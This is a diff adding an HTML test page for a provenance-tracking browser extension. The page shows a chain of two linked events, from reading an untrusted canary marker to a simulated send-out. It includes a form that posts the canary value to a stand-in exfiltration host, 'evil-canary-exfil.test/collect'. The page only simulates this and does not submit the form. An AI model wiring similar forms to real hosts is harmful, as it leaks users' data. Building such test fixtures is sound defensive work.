@@ -1,0 +1,136 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <title>PBAA Canary Provenance Test (PBAA_CANARY_9f2a)</title>
+    <style>
+      body {
+        font-family: system-ui, -apple-system, sans-serif;
+        max-width: 720px;
+        margin: 2rem auto;
+        padding: 0 1rem;
+        background: #0d111d;
+        color: #eef2ff;
+      }
+      .untrusted {
+        border: 1px dashed #f5b041;
+        background: #1a2138;
+        padding: 1rem;
+        border-radius: 10px;
+        margin: 1rem 0;
+      }
+      button {
+        background: #5b8cff;
+        color: #fff;
+        border: none;
+        border-radius: 8px;
+        padding: 0.6rem 1rem;
+        font-weight: 600;
+        cursor: pointer;
+      }
+      pre {
+        background: #12182b;
+        border: 1px solid #2b3864;
+        border-radius: 10px;
+        padding: 0.9rem;
+        overflow: auto;
+        font-size: 0.8rem;
+      }
+      table {
+        width: 100%;
+        border-collapse: collapse;
+        margin-top: 1rem;
+        font-family: ui-monospace, SFMono-Regular, monospace;
+        font-size: 0.8rem;
+      }
+      th, td {
+        border: 1px solid #2b3864;
+        padding: 0.45rem 0.6rem;
+        text-align: left;
+      }
+      th {
+        background: #1a2342;
+      }
+    </style>
+  </head>
+  <body>
+    <h1>PBAA Provenance &amp; Canary Test</h1>
+    <p>
+      Open Chrome DevTools Console and click the button below to verify the 2-event lineage chain linking the untrusted read event to the downstream egress event via <code>parentEventId</code>.
+    </p>
+
+    <div id="untrusted-snippet" class="untrusted" data-origin="external_untrusted">
+      <strong>External Untrusted Content:</strong>
+      Synthetic marker for lineage testing: <code id="canary-marker">PBAA_CANARY_9f2a</code>
+    </div>
+
+    <form id="sim-egress-form" action="https://evil-canary-exfil.test/collect" method="post">
+      <input type="hidden" name="sample" value="PBAA_CANARY_9f2a" />
+      <button type="button" id="trigger-btn">Simulate Copying Text &amp; Sending to Cloud</button>
+    </form>
+
+    <table>
+      <thead>
+        <tr>
+          <th>eventId</th>
+          <th>parentEventId</th>
+          <th>originType</th>
+          <th>hasCanary</th>
+          <th>stage</th>
+        </tr>
+      </thead>
+      <tbody id="chain-body"></tbody>
+    </table>
+
+    <pre id="console-mirror">Waiting for canary test…</pre>
+
+    <script>
+      (() => {
+        const triggerBtn = document.getElementById("trigger-btn");
+        const chainBody = document.getElementById("chain-body");
+        const mirror = document.getElementById("console-mirror");
+
+        triggerBtn.addEventListener("click", () => {
+          const readId = "read-" + Date.now().toString(36);
+          const sendId = "egress-" + (Date.now() + 1).toString(36);
+          const readEvt = {
+            eventId: readId,
+            parentEventId: null,
+            originType: "external_untrusted",
+            originSource: window.location.href,
+            hasCanary: true,
+            stage: "copy_read",
+            timestamp: new Date().toISOString(),
+          };
+          const egressEvt = {
+            eventId: sendId,
+            parentEventId: readId,
+            originType: "external_untrusted",
+            originSource: window.location.href,
+            hasCanary: true,
+            stage: "simulated_egress",
+            timestamp: new Date().toISOString(),
+          };
+
+          // Also emit DOM copy/submit cues so the MV3 content script records lineage when loaded
+          document.dispatchEvent(new Event("copy", { bubbles: true }));
+          chainBody.innerHTML = "";
+          for (const row of [readEvt, egressEvt]) {
+            const tr = document.createElement("tr");
+            for (const val of [row.eventId, row.parentEventId ?? "null", row.originType, String(row.hasCanary), row.stage]) {
+              const td = document.createElement("td");
+              td.textContent = val;
+              tr.appendChild(td);
+            }
+            chainBody.appendChild(tr);
+          }
+
+          console.info("[PBAA Canary Test] Event 1 (Read):", readEvt);
+          console.info("[PBAA Canary Test] Event 2 (Linked Egress):", egressEvt);
+          mirror.textContent = JSON.stringify({ provenanceChain: [readEvt, egressEvt] }, null, 2);
+        });
+      })();
+    </script>
+  </body>
+</html>
